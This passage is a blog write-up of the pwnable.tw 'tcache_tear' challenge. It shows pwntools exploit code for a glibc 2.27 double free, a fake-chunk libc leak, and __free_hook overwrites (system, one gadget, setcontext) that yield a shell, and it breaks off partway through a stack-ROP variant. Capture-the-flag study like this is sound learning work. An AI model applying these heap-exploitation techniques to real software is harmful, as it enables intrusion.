@@ -1,0 +1,346 @@
+<!doctype html>
+<html lang="en" data-palette="malachite" data-f-ga4="G-ZMH6NLL7C7">
+<head>
+<meta charset="UTF-8" />
+	<meta name="viewport" content="width=device-width, initial-scale=1" /><script>try{var t=localStorage.getItem("facet-theme");if(/^(dark|light|auto)$/.test(t))document.documentElement.dataset.theme=t}catch(e){}</script>
+	<meta name="description" content="A pwnable.tw writeup: a double free in tcache, a fake chunk in the name buffer that leaks libc, and four ways to get a shell with only 8 frees, each with a step-by-step memory trace." />
+	<meta name="author" content="Shengtuo Hu" />
+	<meta name="theme-color" content="#13161c" media="(prefers-color-scheme: dark)" />
+	<meta name="theme-color" content="#f5f7f9" media="(prefers-color-scheme: light)" />
+	<title>tcache_tear - nu1lptr</title>
+	<link rel="canonical" href="https://shengtuo.me/blog/pwnable-tw/tcache-tear/" /><link rel="icon" href="https://shengtuo.me/favicon.ico" sizes="32x32" />
+	<link rel="icon" href="https://shengtuo.me/favicon.svg" type="image/svg+xml" />
+	<link rel="apple-touch-icon" href="https://shengtuo.me/apple-touch-icon.png" />
+	<link rel="alternate" type="application/rss+xml" title="nu1lptr - RSS Feed" href="https://shengtuo.me/rss.xml" />
+	<link rel="alternate" type="application/atom+xml" title="nu1lptr - Atom Feed" href="https://shengtuo.me/atom.xml" />
+	<link rel="stylesheet" href="https://shengtuo.me/vendor/facet/dist/facet.css" />
+	<link rel="stylesheet" href="https://shengtuo.me/vendor/facet/dist/cast/cast-layered.css" />
+	<link rel="stylesheet" href="https://shengtuo.me/vendor/facet/dist/icons.css" />
+	<link rel="stylesheet" href="https://shengtuo.me/giallo.css" />
+	<link rel="stylesheet" href="https://shengtuo.me/css/site.css" />
+
+	<meta property="og:site_name" content="nu1lptr" /><meta property="og:title" content="tcache_tear" />
+	<meta property="og:url" content="https://shengtuo.me/blog/pwnable-tw/tcache-tear/" />
+	<meta property="og:description" content="A pwnable.tw writeup: a double free in tcache, a fake chunk in the name buffer that leaks libc, and four ways to get a shell with only 8 frees, each with a step-by-step memory trace." />
+	<meta property="og:image" content="https://shengtuo.me/cards/blog/pwnable-tw/tcache-tear.png" />
+	<meta property="og:locale" content="en_US" />
+	<meta property="og:type" content="article" />
+	<meta property="article:published_time" content="2026-12-31T20:15:00-08:00" />
+	<meta property="article:author" content="Shengtuo Hu" />
+	<meta property="article:tag" content="pwnable.tw" />
+	<meta property="article:tag" content="Reverse Engineering" /><meta name="twitter:card" content="summary_large_image" />
+	<meta name="twitter:title" content="tcache_tear" />
+	<meta name="twitter:description" content="A pwnable.tw writeup: a double free in tcache, a fake chunk in the name buffer that leaks libc, and four ways to get a shell with only 8 frees, each with a step-by-step memory trace." />
+	<meta name="twitter:image" content="https://shengtuo.me/cards/blog/pwnable-tw/tcache-tear.png" />
+	<meta name="twitter:site" content="@nu1lptr_ext" />
+	<meta name="twitter:creator" content="@nu1lptr_ext" /><script type="application/ld+json">
+{
+	"@context": "https://schema.org",
+	"@type": "BlogPosting",
+	"@id": "https://shengtuo.me/blog/pwnable-tw/tcache-tear/#article",
+	"mainEntityOfPage": "https://shengtuo.me/blog/pwnable-tw/tcache-tear/",
+	"url": "https://shengtuo.me/blog/pwnable-tw/tcache-tear/",
+	"headline": "tcache_tear",
+	"description": "A pwnable.tw writeup: a double free in tcache, a fake chunk in the name buffer that leaks libc, and four ways to get a shell with only 8 frees, each with a step-by-step memory trace.",
+	"datePublished": "2026-12-31T20:15:00-08:00",
+	"dateModified": "2026-12-31T20:15:00-08:00",
+	"image": "https://shengtuo.me/cards/blog/pwnable-tw/tcache-tear.png",
+	"keywords": ["pwnable.tw","Reverse Engineering"],
+	"inLanguage": "en",
+	"author": {
+		"@type": "Person",
+		"@id": "https://shengtuo.me/#person",
+		"name": "Shengtuo Hu",
+		"url": "https://shengtuo.me/"
+	},
+	"publisher": { "@id": "https://shengtuo.me/#person" }
+}
+</script>
+
+
+
+</head>
+<body>
+  <a class="f-visually-hidden" href="#main">Skip to content</a>
+  <nav class="f-nav f-nav--fixed" aria-label="Site">
+  <a class="f-nav__brand" href="https://shengtuo.me">nu1lptr</a>
+  <a href="https://shengtuo.me/blog/" aria-current="page">Blog</a>
+  <a href="https://shengtuo.me/projects/">Projects</a>
+  <a href="https://shengtuo.me/resume/">Resume</a>
+  <button class="f-btn f-btn--quiet site-search-open" type="button" aria-label="Search" title="Search (/)" hidden>
+    <svg class="site-search-icon" viewBox="0 0 24 24" aria-hidden="true"><circle cx="10.5" cy="10.5" r="6.5"/><path d="m15.5 15.5 5 5"/></svg>
+  </button>
+  <button class="f-theme-toggle" type="button" data-f-theme-toggle>Auto</button>
+</nav>
+
+  
+<main id="main" class="f-reading f-page f-prose site-post" data-f-code-ln="true" data-f-code-wrap="true" data-f-code-frame="false">
+<header class="f-reading__title">
+  <p class="f-kicker"><a href="https://shengtuo.me/blog/">nu1lptr&#39;s Blog</a></p>
+  <h1>tcache_tear</h1>
+  <p class="f-meta site-post-meta">
+    <time datetime="2026-12-31">Dec 31, 2026</time> · 8 min read · <a href="https://shengtuo.me/tags/pwnable-tw/">pwnable.tw</a> · <a href="https://shengtuo.me/tags/reverse-engineering/">Reverse Engineering</a> · <button class="f-btn f-btn--quiet site-share" type="button">Share</button><span class="site-share-status" role="status"></span>
+  </p>
+</header>
+
+  <ul>
+<li>Tcache Tear (200 pts): <a rel="noopener external" target="_blank" href="https://pwnable.tw/challenge/#33">https://pwnable.tw/challenge/#33</a></li>
+<li>My exploit: <a rel="noopener external" target="_blank" href="https://github.com/h1994st/pwnable/blob/main/pwnable.tw/tcache_tear/exploit.py">https://github.com/h1994st/pwnable/blob/main/pwnable.tw/tcache_tear/exploit.py</a></li>
+</ul>
+<p><code>tcache_tear</code> keeps one pointer, and never clears it after <code>free</code>. With the tcache of glibc 2.27, this double free lets us write to any address we know. In this writeup, we use it to build a fake chunk in the name buffer, free this chunk to leak libc, and then overwrite <code>__free_hook</code>. I also show three other ways to get a shell.</p>
+<h2 id="overview"><a class="zola-anchor" href="#overview" aria-label="Link to this section">#</a>
+Overview</h2>
+<p>The challenge gives us a 64-bit binary and its libc (glibc 2.27).</p>
+<table><thead><tr><th>Protection</th><th>Status</th><th>What it means here</th></tr></thead><tbody>
+<tr><td>RELRO</td><td>Full</td><td>the GOT is read-only, so we need another target</td></tr>
+<tr><td>Canary</td><td>Yes</td><td>not a problem, we never write across one</td></tr>
+<tr><td>NX</td><td>Yes</td><td>no shellcode on the heap</td></tr>
+<tr><td>PIE</td><td>No</td><td>the name buffer and the pointer are at fixed addresses</td></tr>
+</tbody></table>
+<p>The program asks for a name first, and then shows a menu with three useful options. The binary is stripped, so the function names below are mine.</p>
+<pre class="giallo z-code" data-lang="c" data-name="main (decompiled)"><code data-lang="c" data-name="main (decompiled)"><span class="giallo-l"><span class="z-7">char</span><span> name</span><span class="z-3">[</span><span class="z-10">0x20</span><span class="z-3">];</span><span class="z-1 z-i">  // 0x602060</span></span>
+<span class="giallo-l"><span class="z-7">void</span><span class="z-3"> *</span><span>ptr</span><span class="z-3">;</span><span class="z-1 z-i">        // 0x602088</span></span>
+<span class="giallo-l"></span>
+<span class="giallo-l"><span class="z-2">read_str</span><span class="z-3">(</span><span>name</span><span class="z-3">,</span><span class="z-10"> 0x20</span><span class="z-3">);</span></span>
+<span class="giallo-l"><span class="z-3 z-i">while</span><span class="z-3"> (</span><span class="z-10">1</span><span class="z-3">) {</span></span>
+<span class="giallo-l"><span class="z-3 z-i">  switch</span><span class="z-3"> (</span><span class="z-2">read_num</span><span class="z-3">()) {</span></span>
+<span class="giallo-l"><span class="z-3 z-i">    case</span><span class="z-10"> 1</span><span class="z-3">:</span><span class="z-1 z-i">  // Malloc</span></span>
+<span class="giallo-l"><span class="z-9">      size </span><span class="z-3">=</span><span class="z-2"> read_num</span><span class="z-3">();</span></span>
+<span class="giallo-l"><span class="z-3 z-i">      if</span><span class="z-3"> (</span><span class="z-9">size </span><span class="z-3">&lt;=</span><span class="z-10"> 0xff</span><span class="z-3">) {</span></span>
+<span class="giallo-l"><span class="z-9">        ptr </span><span class="z-3">=</span><span class="z-2"> malloc</span><span class="z-3">(</span><span class="z-9">size</span><span class="z-3">);</span></span>
+<span class="giallo-l"><span class="z-2">        read_str</span><span class="z-3">(</span><span class="z-9">ptr</span><span class="z-3">,</span><span class="z-9"> size </span><span class="z-3">-</span><span class="z-10"> 0x10</span><span class="z-3">);</span></span>
+<span class="giallo-l"><span class="z-2">        puts</span><span class="z-3">(&quot;</span><span class="z-6">Done !</span><span class="z-3">&quot;);</span></span>
+<span class="giallo-l"><span class="z-3">      }</span></span>
+<span class="giallo-l"><span class="z-3 z-i">      break</span><span class="z-3">;</span></span>
+<span class="giallo-l"><span class="z-3 z-i">    case</span><span class="z-10"> 2</span><span class="z-3">:</span><span class="z-1 z-i">  // Free</span></span>
+<span class="giallo-l"><span class="z-3 z-i">      if</span><span class="z-3"> (</span><span class="z-9">frees </span><span class="z-3">&lt;=</span><span class="z-10"> 7</span><span class="z-3">) {</span></span>
+<span class="giallo-l"><span class="z-2">        free</span><span class="z-3">(</span><span class="z-9">ptr</span><span class="z-3">);</span><span class="z-1 z-i">  // ptr is not cleared!</span></span>
+<span class="giallo-l"><span class="z-9">        frees</span><span class="z-3">++;</span></span>
+<span class="giallo-l"><span class="z-3">      }</span></span>
+<span class="giallo-l"><span class="z-3 z-i">      break</span><span class="z-3">;</span></span>
+<span class="giallo-l"><span class="z-3 z-i">    case</span><span class="z-10"> 3</span><span class="z-3">:</span><span class="z-1 z-i">  // Info</span></span>
+<span class="giallo-l"><span class="z-2">      write</span><span class="z-3">(</span><span class="z-10">1</span><span class="z-3">,</span><span class="z-9"> name</span><span class="z-3">,</span><span class="z-10"> 0x20</span><span class="z-3">);</span></span>
+<span class="giallo-l"><span class="z-3 z-i">      break</span><span class="z-3">;</span></span>
+<span class="giallo-l"><span class="z-3">  }</span></span>
+<span class="giallo-l"><span class="z-3">}</span></span></code></pre><h2 id="the-bug"><a class="zola-anchor" href="#the-bug" aria-label="Link to this section">#</a>
+The Bug</h2>
+<p>There are two bugs:</p>
+<ol>
+<li><strong>Double free.</strong> <code>free(ptr)</code> does not clear <code>ptr</code>, so we can free the same chunk again.</li>
+<li><strong>Integer underflow.</strong> The program reads <code>size - 0x10</code> bytes. If the size is 8, the length becomes <code>0xfffffff8</code>, and the read has no practical limit.</li>
+</ol>
+<p>The first bug is enough for the main exploit. I use the second one only for stack ROP, at the end.</p>
+<p>There are also some limits:</p>
+<ul>
+<li>We have only 8 frees.</li>
+<li>There is only one pointer, and it always points to the latest chunk.</li>
+<li>"Info" prints the name, and nothing else. A libc address in a heap chunk does not help, because we cannot print it.</li>
+</ul>
+<h2 id="four-ways-to-a-shell"><a class="zola-anchor" href="#four-ways-to-a-shell" aria-label="Link to this section">#</a>
+Four Ways to a Shell</h2>
+<p>The GOT is read-only, so we have to overwrite something else. I tried four ways, and all of them use the same double free:</p>
+<table><thead><tr><th>Way</th><th>Overwrites</th><th>What we control</th><th>Frees</th></tr></thead><tbody>
+<tr><td><code>system</code></td><td><code>__free_hook</code></td><td>the command</td><td>8</td></tr>
+<tr><td>One gadget</td><td><code>__free_hook</code></td><td>nothing else</td><td>8</td></tr>
+<tr><td><code>setcontext+53</code></td><td><code>__free_hook</code></td><td><code>rip</code>, <code>rsp</code> and more</td><td>8</td></tr>
+<tr><td>Stack ROP</td><td><code>stdout</code>, then a return address</td><td>the whole ROP chain</td><td>7</td></tr>
+</tbody></table>
+<p>The first three are the same until the libc leak. After that, each of them writes a different value to <code>__free_hook</code>. Stack ROP needs a different setup, because it has one more address to leak.</p>
+<h2 id="step-by-step"><a class="zola-anchor" href="#step-by-step" aria-label="Link to this section">#</a>
+Step by Step</h2>
+<p>Before going through the exploit, here is the whole process with <code>system</code>, the first of the four ways. The other three have their own traces in "Other Ways to a Shell". One gadget and <code>setcontext+53</code> start after the libc leak, and stack ROP starts from the beginning. Every value comes from one run of each way, with ASLR off. Use the buttons, or the arrow keys after clicking one of them.</p>
+<figure class="f-figure f-figure--bare f-wide">
+<div class="f-trace" data-f-trace="trace.json" style="--f-trace-label: 9ch;--f-trace-value: 14.5ch;"><p>This step-by-step memory trace needs JavaScript.</p></div>
+<figcaption>The name buffer, the fake chunks, __free_hook and the free lists, one qword per row. The ptr tag shows the address that the next free uses. The binary was loaded with the challenge's libc; the remote addresses are different, but the offsets are the same.</figcaption>
+</figure>
+<h2 id="writing-to-any-address"><a class="zola-anchor" href="#writing-to-any-address" aria-label="Link to this section">#</a>
+Writing to Any Address</h2>
+<p>A tcache bin is a singly linked list, and the <code>next</code> pointer is in the first 8 bytes of each free chunk. glibc 2.27 does not check for double frees in tcache. The <code>key</code> field, which detects them, was added in glibc 2.29.</p>
+<p>So, if we free a chunk twice, its <code>next</code> points to the chunk itself. After that, <code>malloc</code> returns the chunk, but the chunk is also still in the bin. Our data overwrites <code>next</code>:</p>
+<pre class="giallo z-code" data-lang="python"><code data-lang="python"><span class="giallo-l"><span class="z-7">def</span><span class="z-2"> write</span><span class="z-3">(</span><span class=" z-i">size</span><span class="z-3">,</span><span class=" z-i"> addr</span><span class="z-3">,</span><span class=" z-i"> data</span><span class="z-3">):</span></span>
+<span class="giallo-l"><span class="z-2">    malloc</span><span class="z-3">(</span><span class="z-2">size</span><span class="z-3">,</span><span class="z-7"> b</span><span class="z-3">&quot;</span><span class="z-6">AAAAAAAA</span><span class="z-3">&quot;)</span></span>
+<span class="giallo-l"><span class="z-2">    free</span><span class="z-3">()</span></span>
+<span class="giallo-l"><span class="z-2">    free</span><span class="z-3">()</span><span class="z-1 z-i">                     # next points to the chunk itself</span></span>
+<span class="giallo-l"><span class="z-2">    malloc</span><span class="z-3">(</span><span class="z-2">size</span><span class="z-3">,</span><span class="z-2"> p64</span><span class="z-3">(</span><span class="z-2">addr</span><span class="z-3">))</span><span class="z-1 z-i">    # overwrite next</span></span>
+<span class="giallo-l"><span class="z-2">    malloc</span><span class="z-3">(</span><span class="z-2">size</span><span class="z-3">,</span><span class="z-7"> b</span><span class="z-3">&quot;</span><span class="z-6">deadbeef</span><span class="z-3">&quot;)</span><span class="z-1 z-i">  # the head of the bin is now addr</span></span>
+<span class="giallo-l"><span class="z-2">    malloc</span><span class="z-3">(</span><span class="z-2">size</span><span class="z-3">,</span><span class="z-2"> data</span><span class="z-3">)</span><span class="z-1 z-i">         # returns addr</span></span></code></pre>
+<p>The last <code>malloc</code> runs when the count of the bin is already 0. This works because glibc 2.27 only checks that the head of the bin is not <code>NULL</code>.</p>
+<p>Each call of <code>write</code> costs 2 of the 8 frees. Also, each call needs a new size. Afterwards, the head of the bin is the value that was stored at <code>addr</code>, so the bin is not safe to use again.</p>
+<h2 id="a-fake-chunk-in-the-name-buffer"><a class="zola-anchor" href="#a-fake-chunk-in-the-name-buffer" aria-label="Link to this section">#</a>
+A Fake Chunk in the Name Buffer</h2>
+<p>To leak libc, we want a chunk in the unsorted bin. This bin is a circular list, and its head is in <code>main_arena</code>, which is in libc. If a chunk is the only one in the bin, its <code>fd</code> and <code>bk</code> both point to the head.</p>
+<p>"Info" only prints the name, so the chunk has to be in the name buffer. We control this buffer, and its address is fixed, so we can write a chunk header there:</p>
+<pre class="giallo z-code" data-lang="python"><code data-lang="python"><span class="giallo-l"><span class="z-1 z-i"># prev_size = 0, size = 0x500 | PREV_INUSE</span></span>
+<span class="giallo-l"><span class="z-2">init_name</span><span class="z-3">(</span><span class="z-2">flat</span><span class="z-3">(</span><span class="z-2">p64</span><span class="z-3">(</span><span class="z-10">0</span><span class="z-3">),</span><span class="z-2"> p64</span><span class="z-3">(</span><span class="z-7">0x</span><span class="z-10">501</span><span class="z-3">)))</span></span></code></pre>
+<p>I call this chunk "A". Why <code>0x500</code>? tcache takes chunks up to <code>0x410</code>, and a larger chunk goes directly into the unsorted bin.</p>
+<p>However, <code>free</code> also checks what follows the chunk. We need two more fake chunks after A, "B" and "C":</p>
+<table><thead><tr><th>Chunk</th><th>Address</th><th>Size field</th><th>What <code>free</code> reads from it</th></tr></thead><tbody>
+<tr><td>A</td><td><code>0x602060</code></td><td><code>0x501</code></td><td>the previous chunk is in use, so no merge</td></tr>
+<tr><td>B</td><td><code>0x602560</code></td><td><code>0x21</code></td><td>A is in use, so this is not a double free</td></tr>
+<tr><td>C</td><td><code>0x602580</code></td><td><code>0x21</code></td><td>B is in use, so there is no merge with B</td></tr>
+</tbody></table>
+<p>The lowest bit of a size field is <code>PREV_INUSE</code>, so the state of each chunk is in the header of the next one. If one of them is missing, glibc aborts:</p>
+<ul>
+<li>Without B and C: <code>double free or corruption (!prev)</code></li>
+<li>Without C: <code>corrupted size vs. prev_size</code>, because <code>free</code> tries to remove B from a list</li>
+</ul>
+<p>We write B and C with the first <code>write</code>:</p>
+<pre class="giallo z-code" data-lang="python"><code data-lang="python"><span class="giallo-l"><span>next_chunks</span><span class="z-3"> =</span><span class="z-2"> flat</span><span class="z-3">(</span><span class="z-2">p64</span><span class="z-3">(</span><span class="z-10">0</span><span class="z-3">),</span><span class="z-2"> p64</span><span class="z-3">(</span><span class="z-7">0x</span><span class="z-10">21</span><span class="z-3">),</span><span class="z-2"> p64</span><span class="z-3">(</span><span class="z-10">0</span><span class="z-3">),</span><span class="z-2"> p64</span><span class="z-3">(</span><span class="z-10">0</span><span class="z-3">)) *</span><span class="z-10"> 2</span></span>
+<span class="giallo-l"><span class="z-2">write</span><span class="z-3">(</span><span class="z-7">0x</span><span class="z-10">50</span><span class="z-3">,</span><span class="z-2"> name_addr</span><span class="z-3"> +</span><span class="z-7"> 0x</span><span class="z-10">500</span><span class="z-3">,</span><span class="z-2"> next_chunks</span><span class="z-3">)</span></span></code></pre><h2 id="leaking-libc"><a class="zola-anchor" href="#leaking-libc" aria-label="Link to this section">#</a>
+Leaking libc</h2>
+<p>Everything is ready, but <code>ptr</code> does not point to A yet. The second <code>write</code> fixes this. Its data does not matter. We only need the last <code>malloc</code> to return <code>0x602070</code>, the user pointer of A, because the program stores this address in <code>ptr</code>.</p>
+<pre class="giallo z-code" data-lang="python"><code data-lang="python"><span class="giallo-l"><span class="z-2">write</span><span class="z-3">(</span><span class="z-7">0x</span><span class="z-10">60</span><span class="z-3">,</span><span class="z-2"> name_addr</span><span class="z-3"> +</span><span class="z-7"> 0x</span><span class="z-10">10</span><span class="z-3">,</span><span class="z-7"> b</span><span class="z-3">&quot;</span><span class="z-6">a</span><span class="z-3">&quot;)</span></span>
+<span class="giallo-l"><span class="z-2">free</span><span class="z-3">()</span></span></code></pre>
+<p>Now A is in the unsorted bin, and <code>fd</code> is at offset <code>0x10</code> of the name buffer. "Info" prints it:</p>
+<pre class="giallo z-code" data-lang="python"><code data-lang="python"><span class="giallo-l"><span class="z-2">info</span><span class="z-3">()</span></span>
+<span class="giallo-l"><span>io</span><span class="z-3">.</span><span class="z-2">recvuntil</span><span class="z-3">(</span><span class="z-7">b</span><span class="z-3">&quot;</span><span class="z-6">Name :</span><span class="z-3">&quot;)</span></span>
+<span class="giallo-l"><span>io</span><span class="z-3">.</span><span class="z-2">recvn</span><span class="z-3">(</span><span class="z-7">0x</span><span class="z-10">10</span><span class="z-3">)</span></span>
+<span class="giallo-l"><span>leaked_unsorted_bin_head</span><span class="z-3"> =</span><span class="z-2"> u64</span><span class="z-3">(</span><span class="z-2">io</span><span class="z-3">.</span><span class="z-2">recvn</span><span class="z-3">(</span><span class="z-10">8</span><span class="z-3">))</span></span>
+<span class="giallo-l"></span>
+<span class="giallo-l"><span>main_arena_offset</span><span class="z-3"> =</span><span> libc</span><span class="z-3">.</span><span class="z-9">sym</span><span class="z-3">[&quot;</span><span class="z-6">__malloc_hook</span><span class="z-3">&quot;] +</span><span class="z-7"> 0x</span><span class="z-10">10</span></span>
+<span class="giallo-l"><span>libc</span><span class="z-3">.</span><span class="z-9">address</span><span class="z-3"> =</span><span> leaked_unsorted_bin_head</span><span class="z-3"> - (</span><span>main_arena_offset</span><span class="z-3"> +</span><span class="z-7"> 0x</span><span class="z-10">60</span><span class="z-3">)</span></span></code></pre>
+<p><code>main_arena</code> has no exported symbol, but in this libc, it is <code>0x10</code> bytes after <code>__malloc_hook</code>. The head of the unsorted bin is at <code>main_arena + 0x60</code>.</p>
+<blockquote class="markdown-alert-note">
+<p><code>ptr</code> is at <code>0x602088</code>, which is inside A. For a large chunk, <code>free</code> also clears <code>fd_nextsize</code> and <code>bk_nextsize</code>, and the second one is exactly at this address. So, <code>ptr</code> becomes <code>NULL</code> after this <code>free</code>. This does not matter, because the next <code>malloc</code> sets it again.</p>
+</blockquote>
+<h2 id="getting-a-shell"><a class="zola-anchor" href="#getting-a-shell" aria-label="Link to this section">#</a>
+Getting a Shell</h2>
+<p>glibc 2.27 still has <code>__free_hook</code>. If this pointer is set, <code>free(ptr)</code> calls <code>__free_hook(ptr)</code> first. We replace it with <code>system</code>:</p>
+<pre class="giallo z-code" data-lang="python"><code data-lang="python"><span class="giallo-l"><span class="z-2">write</span><span class="z-3">(</span><span class="z-7">0x</span><span class="z-10">70</span><span class="z-3">,</span><span class="z-2"> libc</span><span class="z-3">.</span><span class="z-9">sym</span><span class="z-3">[&quot;</span><span class="z-6">__free_hook</span><span class="z-3">&quot;],</span><span class="z-2"> p64</span><span class="z-3">(</span><span class="z-2">libc</span><span class="z-3">.</span><span class="z-9">sym</span><span class="z-3">[&quot;</span><span class="z-6">system</span><span class="z-3">&quot;]))</span></span>
+<span class="giallo-l"><span class="z-2">malloc</span><span class="z-3">(</span><span class="z-7">0x</span><span class="z-10">80</span><span class="z-3">,</span><span class="z-7"> b</span><span class="z-3">&quot;</span><span class="z-6">/bin/sh</span><span>\x00</span><span class="z-3">&quot;)</span></span>
+<span class="giallo-l"><span class="z-2">free</span><span class="z-3">()</span></span></code></pre>
+<p>After <code>write</code>, <code>ptr</code> points to the hook itself. So, we need one more <code>malloc</code> to move <code>ptr</code> to a chunk with our command. Then, <code>free(ptr)</code> is <code>system("/bin/sh")</code>, and we get a shell.</p>
+<p>This uses exactly 8 frees: 2 for B and C, 2 for <code>ptr</code>, 1 for the leak, 2 for the hook, and 1 to call it.</p>
+<h2 id="other-ways-to-a-shell"><a class="zola-anchor" href="#other-ways-to-a-shell" aria-label="Link to this section">#</a>
+Other Ways to a Shell</h2>
+<p><code>system</code> is the simplest way here. The other three use the same bug.</p>
+<h3 id="one-gadget"><a class="zola-anchor" href="#one-gadget" aria-label="Link to this section">#</a>
+One gadget</h3>
+<p>A one gadget is an address in libc that runs <code>execve("/bin/sh", ...)</code>. We do not need a command, but each gadget has a constraint on the registers or the stack. <a rel="noopener external" target="_blank" href="https://github.com/david942j/one_gadget"><code>one_gadget</code></a> finds four of them in this libc, and only <code>0x4f322</code> works here:</p>
+<pre class="giallo z-code" data-lang="python"><code data-lang="python"><span class="giallo-l"><span class="z-2">write</span><span class="z-3">(</span><span class="z-7">0x</span><span class="z-10">70</span><span class="z-3">,</span><span class="z-2"> libc</span><span class="z-3">.</span><span class="z-9">sym</span><span class="z-3">[&quot;</span><span class="z-6">__free_hook</span><span class="z-3">&quot;],</span><span class="z-2"> p64</span><span class="z-3">(</span><span class="z-2">libc</span><span class="z-3">.</span><span class="z-9">address</span><span class="z-3"> +</span><span class="z-7"> 0x</span><span class="z-10">4F322</span><span class="z-3">))</span></span>
+<span class="giallo-l"><span class="z-2">free</span><span class="z-3">()</span></span></code></pre>
+<p>It uses <code>rsp+0x40</code> as <code>argv</code>, so <code>[rsp+0x40]</code> has to be <code>NULL</code> or the start of a valid <code>argv</code>. When the hook is called, this value happens to be 0. With the other three, the program crashes.</p>
+<figure class="f-figure f-figure--bare f-wide">
+<div class="f-trace" data-f-trace="trace-one-gadget.json" style="--f-trace-label: 9ch;--f-trace-value: 14.5ch;"><p>This step-by-step memory trace needs JavaScript.</p></div>
+<figcaption>One gadget, after the libc leak: the front of A, __free_hook, and the stack slot that the gadget uses as argv.</figcaption>
+</figure>
+<h3 id="setcontext"><a class="zola-anchor" href="#setcontext" aria-label="Link to this section">#</a>
+setcontext</h3>
+<p><code>setcontext</code> loads the registers from a struct, and <code>rdi</code> points to this struct. As a free hook, <code>rdi</code> is the chunk that we free, so we control all these registers:</p>
+<pre class="giallo z-code" data-lang="python"><code data-lang="python"><span class="giallo-l"><span class="z-2">write</span><span class="z-3">(</span><span class="z-7">0x</span><span class="z-10">70</span><span class="z-3">,</span><span class="z-2"> libc</span><span class="z-3">.</span><span class="z-9">sym</span><span class="z-3">[&quot;</span><span class="z-6">__free_hook</span><span class="z-3">&quot;],</span><span class="z-2"> p64</span><span class="z-3">(</span><span class="z-2">libc</span><span class="z-3">.</span><span class="z-9">sym</span><span class="z-3">[&quot;</span><span class="z-6">setcontext</span><span class="z-3">&quot;] +</span><span class="z-10"> 53</span><span class="z-3">))</span></span>
+<span class="giallo-l"></span>
+<span class="giallo-l"><span>frame</span><span class="z-3"> =</span><span class="z-2"> SigreturnFrame</span><span class="z-3">()</span></span>
+<span class="giallo-l"><span>frame</span><span class="z-3">.</span><span class="z-9">rdi</span><span class="z-3"> =</span><span class="z-2"> next</span><span class="z-3">(</span><span class="z-2">libc</span><span class="z-3">.</span><span class="z-2">search</span><span class="z-3">(</span><span class="z-7">b</span><span class="z-3">&quot;</span><span class="z-6">/bin/sh</span><span>\x00</span><span class="z-3">&quot;))</span></span>
+<span class="giallo-l"><span>frame</span><span class="z-3">.</span><span class="z-9">rsi</span><span class="z-3"> =</span><span class="z-10"> 0</span></span>
+<span class="giallo-l"><span>frame</span><span class="z-3">.</span><span class="z-9">rdx</span><span class="z-3"> =</span><span class="z-10"> 0</span></span>
+<span class="giallo-l"><span>frame</span><span class="z-3">.</span><span class="z-9">rsp</span><span class="z-3"> =</span><span class="z-7"> 0x</span><span class="z-10">602800</span></span>
+<span class="giallo-l"><span>frame</span><span class="z-3">.</span><span class="z-9">rip</span><span class="z-3"> =</span><span> libc</span><span class="z-3">.</span><span class="z-9">sym</span><span class="z-3">[&quot;</span><span class="z-6">execve</span><span class="z-3">&quot;]</span></span>
+<span class="giallo-l"><span class="z-2">malloc</span><span class="z-3">(</span><span class="z-7">0x</span><span class="z-10">F0</span><span class="z-3">,</span><span class="z-12"> bytes</span><span class="z-3">(</span><span class="z-2">frame</span><span class="z-3">)[:</span><span class="z-7">0x</span><span class="z-10">B0</span><span class="z-3">])</span></span>
+<span class="giallo-l"><span class="z-2">free</span><span class="z-3">()</span></span></code></pre>
+<ul>
+<li><code>+53</code> skips <code>fldenv [rcx]</code>, which needs another valid pointer in the struct.</li>
+<li><code>SigreturnFrame</code> of pwntools has the same layout, so we can use it to build the struct. There is no sigreturn here.</li>
+<li><code>setcontext</code> pushes the new <code>rip</code> on the new stack, so <code>rsp</code> has to be writable. <code>0x602800</code> is in the unused part of the <code>.bss</code> page.</li>
+</ul>
+<p>This is more than we need for <code>execve</code>. It is useful when seccomp blocks <code>execve</code>, because we can move <code>rsp</code> to a longer ROP chain. Note that, since glibc 2.29, <code>setcontext</code> takes the struct from <code>rdx</code> instead of <code>rdi</code>.</p>
+<figure class="f-figure f-figure--bare f-wide">
+<div class="f-trace" data-f-trace="trace-setcontext.json" style="--f-trace-label: 9ch;--f-trace-value: 14.5ch;"><p>This step-by-step memory trace needs JavaScript.</p></div>
+<figcaption>setcontext+53, after the libc leak: __free_hook and the chunk that holds the registers.</figcaption>
+</figure>
+<h3 id="stack-rop"><a class="zola-anchor" href="#stack-rop" aria-label="Link to this section">#</a>
+Stack ROP</h3>
+<p>glibc 2.34 removed the malloc hooks, so the last way does not use them. It overwrites a return address on the stack.</p>
+<figure class="f-figure f-figure--bare f-wide">
+<div class="f-trace" data-f-trace="trace-stack-rop.json" style="--f-trace-label: 9ch;--f-trace-value: 14.5ch;"><p>This step-by-step memory trace needs JavaScript.</p></div>
+<figcaption>Stack ROP, from the beginning: the fake chunks, stdout and the stack. The name is already in the buffer.</figcaption>
+</figure>
+<p>The first problem is the number of frees. We need two more calls of <code>write</code> after the leak: one to leak a stack address, and one to overwrite the return address. With the same setup as before, this is <code>2 + 2 + 1 + 2 + 2 = 9</code>, but we only have 8.</p>
+<p>This is where the integer underflow helps. With size 8, one long write replaces the first two:</p>
+<pre class="giallo z-code" data-lang="python"><code data-lang="python"><span class="giallo-l"><span>data</span><span class="z-3"> =</span><span class="z-2"> flat</span><span class="z-3">(</span></span>
+<span class="giallo-l"><span class="z-3">    {</span></span>
+<span class="giallo-l"><span class="z-7">        0x</span><span class="z-10">18</span><span class="z-3">:</span><span class="z-2"> p64</span><span class="z-3">(</span><span class="z-2">fake_chunk</span><span class="z-3">),</span><span class="z-1 z-i">  # ptr itself</span></span>
+<span class="giallo-l"><span class="z-7">        0x</span><span class="z-10">4F0</span><span class="z-3">:</span><span class="z-2"> next_chunks</span><span class="z-3">,</span><span class="z-1 z-i">     # B and C</span></span>
+<span class="giallo-l"><span class="z-3">    },</span></span>
+<span class="giallo-l"><span class=" z-i">    filler</span><span class="z-3">=</span><span class="z-7">b</span><span class="z-3">&quot;</span><span>\x00</span><span class="z-3">&quot;,</span></span>
+<span class="giallo-l"><span class="z-3">)</span></span>
+<span class="giallo-l"><span class="z-2">write</span><span class="z-3">(</span><span class="z-10">8</span><span class="z-3">,</span><span class="z-2"> fake_chunk</span><span class="z-3">,</span><span class="z-2"> data</span><span class="z-3">)</span><span class="z-1 z-i">      # fake_chunk = 0x602070</span></span></code></pre>
+<p>It starts at the user pointer of A and ends after C. <code>ptr</code> is in this range, so the data has to contain the right value for it. Now, the total is 7, and the libc leak works as before.</p>
